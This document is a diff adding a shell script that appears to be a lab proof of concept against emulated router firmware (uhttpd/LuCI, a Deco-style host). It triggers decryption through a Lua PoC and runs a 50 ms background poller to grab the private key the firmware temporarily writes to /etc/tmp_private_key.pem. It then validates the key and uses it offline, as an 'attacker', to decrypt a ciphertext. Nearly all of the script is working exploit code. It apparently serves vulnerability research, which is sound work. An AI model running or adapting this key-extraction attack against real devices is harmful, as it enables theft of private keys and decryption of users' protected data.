@@ -1,0 +1,35 @@
+#!/bin/sh
+# Guest-side lab script (runs on ttyAMA1 with the firmware's own /bin/sh once the
+# firmware has booted).  Only calls firmware binaries; /lab/busybox is the Alpine
+# helper used for sleep/netstat because the firmware BusyBox lacks some applets.
+bb() { /lab/ld-musl-aarch64.so.1 /lab/busybox "$@"; }
+n=0
+while [ ! -f /tmp/dut_bootdone ] && [ $n -lt 150 ]; do bb sleep 1; n=$((n+1)); done
+echo "=== LAB PoC start; uptime$(bb cat /proc/uptime); /tmp/dut_bootdone (firmware end-of-boot marker): $([ -f /tmp/dut_bootdone ] && echo present || echo absent) ==="
+echo "--- TCP/UDP listeners (firmware netstat):"
+bb netstat -lntup 2>/dev/null | bb grep -E ':(80|443|20002|20003) '
+UP=$(bb pidof uhttpd | bb awk '{print $1}')
+echo "--- uhttpd pid $UP; cwd=$(readlink /proc/$UP/cwd); cmd: $(tr '\0' ' ' < /proc/$UP/cmdline)"
+echo "--- HTTP dispatcher on plain TCP/80 from inside the guest:"
+bb wget -q -O - --header 'Host: tplinkdeco.net' 'http://127.0.0.1/cgi-bin/luci/' 2>&1 | bb head -c 240; echo
+echo "=== LAB PoC 1: device-side decryption with firmware tools only (cwd=/, as for uhttpd) ==="
+cd /
+echo "before the call: $(ls -l /etc/tmp_private_key.pem 2>&1)"
+( n=0; while [ $n -lt 800 ]; do
+    if [ -s /etc/tmp_private_key.pem ]; then cat /etc/tmp_private_key.pem > /tmp/lab_keydump.pem; break; fi
+    bb sleep 0.05; n=$((n+1)); done ) &
+WP=$!
+lua /lab/poc.lua '@@CT_B64@@'
+bb kill $WP 2>/dev/null; wait $WP 2>/dev/null
+echo "after the call : $(ls -l /etc/tmp_private_key.pem 2>&1)"
+echo "--- key material the module wrote to /etc/tmp_private_key.pem while decrypting (dumped by a 50 ms poller):"
+bb head -n 2 /tmp/lab_keydump.pem; echo "[... $(bb wc -l < /tmp/lab_keydump.pem) lines in total ...]"; bb tail -n 1 /tmp/lab_keydump.pem
+echo "sha256 of the runtime key file: $(sha256sum /tmp/lab_keydump.pem | bb cut -d' ' -f1)"
+echo "--- firmware openssl on the dumped runtime key: $(openssl version)"
+openssl rsa -in /tmp/lab_keydump.pem -check -noout
+echo "=== LAB PoC 2: attacker, offline: firmware openssl + the extracted key ==="
+printf '%s' '@@CT_B64@@' | bb base64 -d > /tmp/lab_ct.bin
+echo "ciphertext blob: $(bb wc -c < /tmp/lab_ct.bin) bytes; plaintext:"
+openssl rsautl -decrypt -inkey /tmp/lab_keydump.pem -in /tmp/lab_ct.bin; echo
+echo "=== LAB PoC done ==="
+bb sleep 600
